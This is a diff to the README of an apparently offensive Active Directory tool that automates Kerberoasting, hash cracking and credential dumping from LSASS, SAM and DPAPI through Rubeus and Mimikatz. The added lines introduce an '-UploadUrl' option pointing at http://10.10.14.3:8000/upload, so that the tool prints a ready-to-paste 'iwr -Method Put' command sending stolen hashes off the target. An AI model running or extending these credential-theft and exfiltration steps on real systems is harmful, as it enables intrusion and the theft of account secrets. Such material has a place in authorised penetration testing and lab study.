@@ -20,6 +20,9 @@ powershell -ep bypass -f markad.ps1
 # Fully automated: recon, roast, crack, dump creds if elevated -- no prompts
 powershell -ep bypass -f markad.ps1 -Auto -Wordlist rockyou.txt
 
+# hashcat isn't on the target -- have it print the exact upload command instead
+powershell -ep bypass -f markad.ps1 -UploadUrl http://10.10.14.3:8000/upload
+
 # Point at engines that aren't next to the scripts
 powershell -ep bypass -f markad.ps1 -RubeusPath C:\Tools\Rubeus.exe -MimikatzPath C:\Tools\mimikatz\x64\mimikatz.exe
 ```
@@ -38,6 +41,10 @@ laid out, for dev use). Override either with `-RoastScript` / `-KatzScript`.
    - Asks (or, with `-Auto`, just proceeds) to request + crack tickets for
      every Kerberoastable account, via markroast's RC4/AES-aware hashcat
      export.
+   - If hashcat isn't on this box (the normal case for a Windows target),
+     markroast prints the exact transfer command itself — pass `-UploadUrl`
+     so that's a ready-to-paste `iwr -Method Put` line instead of a manual
+     step you have to remember.
 3. **Step 2 — Credential dumping** (needs local admin):
    - If elevated: runs markkatz across LSASS/SAM/DPAPI.
    - If **not** elevated: instead of dead air, it checks whether Step 1
@@ -53,7 +60,8 @@ laid out, for dev use). Override either with `-RoastScript` / `-KatzScript`.
 | Flag | Purpose |
 |------|---------|
 | `-Auto` | Non-interactive: proceed through every step without prompting |
-| `-Wordlist <path>` | Passed through to markroast for Kerberoast hash cracking |
+| `-Wordlist <path>` | Passed through to markroast/markkatz for hash cracking, if hashcat is on this box |
+| `-UploadUrl <url>` | Passed through to markroast/markkatz -- when hashcat isn't found locally (the common case), they print the exact `iwr -Method Put` command to send hashes to this URL instead of leaving you to work it out |
 | `-RubeusPath` / `-MimikatzPath` | Passed through to markroast / markkatz |
 | `-RoastScript` / `-KatzScript` | Override where the two sub-tools live |
 | `-OutDir <path>` | Where markad's own intermediate JSON files land (default: current directory) |
